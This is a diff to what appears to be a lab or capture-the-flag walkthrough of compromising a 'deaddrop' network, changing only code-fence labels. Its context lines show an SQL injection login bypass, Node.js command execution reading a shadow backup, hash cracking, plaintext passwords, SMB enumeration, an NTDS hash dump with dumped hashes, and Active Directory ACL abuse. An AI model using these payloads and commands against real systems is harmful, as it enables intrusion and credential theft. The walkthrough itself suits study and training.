@@ -31,7 +31,7 @@ The observations in this case inform a review of directory identity and delegati
 
 ## Network Map
 
-```
+```text
 Internet
     └── WebServer (192.168.11.200) ← initial foothold
             └── Internal Network
@@ -47,7 +47,7 @@ Internet
 nmap -sVC -p22,80 192.168.11.200 -n -Pn -oN service
 ```
 
-```
+```text
 PORT   STATE SERVICE VERSION
 22/tcp open  ssh     OpenSSH 9.6p1 Ubuntu
 80/tcp open  http    Node.js Express framework
@@ -61,7 +61,7 @@ The web server exposes a login form at `/login`.
 
 ### 2.1 SQL Injection — Login Bypass
 
-```
+```text
 username=' OR 1=1--
 password=x
 ```
@@ -92,7 +92,7 @@ const result = execSync('cat backup/shadow.bak').toString();
 throw new Error(result);
 ```
 
-```
+```text
 svc-drop:$6$f1331af25300c7f3$7twueSf8eUyvgYnPWElPYpspGgBuYJ.TMGrPZ2OBC6pGq18ZGkkPke9S0tRlQ3EpiRLWEqhgnqkh2BOHfdCCH0:...
 ```
 
@@ -102,7 +102,7 @@ svc-drop:$6$f1331af25300c7f3$7twueSf8eUyvgYnPWElPYpspGgBuYJ.TMGrPZ2OBC6pGq18ZGkk
 hashcat -m 1800 hash.txt /usr/share/wordlists/rockyou.txt
 ```
 
-```
+```text
 svc-drop : dropsofjupiter
 ```
 
@@ -134,7 +134,7 @@ scp svc-drop@192.168.11.200:/opt/app/db/deaddrop.db .
 strings deaddrop.db
 ```
 
-```
+```text
 admin      : SuperSecretAdm1n!
 svc-backup : BackupAgent2024
 ```
@@ -181,7 +181,7 @@ for p in ports:
 "
 ```
 
-```
+```text
 [OPEN] 53   DNS
 [OPEN] 88   Kerberos
 [OPEN] 139  NetBIOS
@@ -205,7 +205,7 @@ proxychains netexec smb 192.168.11.100 \
   -u 'j.harris' -p 'DropsOfJupiter2026!' --shares
 ```
 
-```
+```text
 ADMIN$    READ,WRITE   Remote Admin
 C$        READ,WRITE   Default share
 NETLOGON  READ,WRITE   Logon server share
@@ -220,7 +220,7 @@ proxychains netexec smb 192.168.11.100 \
   -u 'j.harris' -p 'DropsOfJupiter2026!' --ntds
 ```
 
-```
+```text
 Administrator:500:aad3b435b51404ee:a42d71291745caecf02b93806a019292:::
 krbtgt:502:aad3b435b51404ee:44455923f96a908df804161d2e771e62:::
 j.harris:1103:aad3b435b51404ee:3405b47e83d3d15c023c767ac9ab77cc:::
@@ -254,7 +254,7 @@ Get-DomainObjectAcl -ResolveGUIDs | Where-Object {
 
 **Key findings:**
 
-```
+```text
 ObjectDN              : CN=ITSupport-Admins,CN=Users,DC=deaddrop,DC=loc
 ActiveDirectoryRights : WriteProperty
 ObjectAceType         : Self-Membership        ← AddSelf
@@ -297,7 +297,7 @@ type C:\Users\Administrator\Desktop\flag.txt
 
 ## 8. Attack Chain Summary
 
-```
+```text
 SQLi login bypass
     → Node.js RCE (shadow.bak)
         → SSH as svc-drop
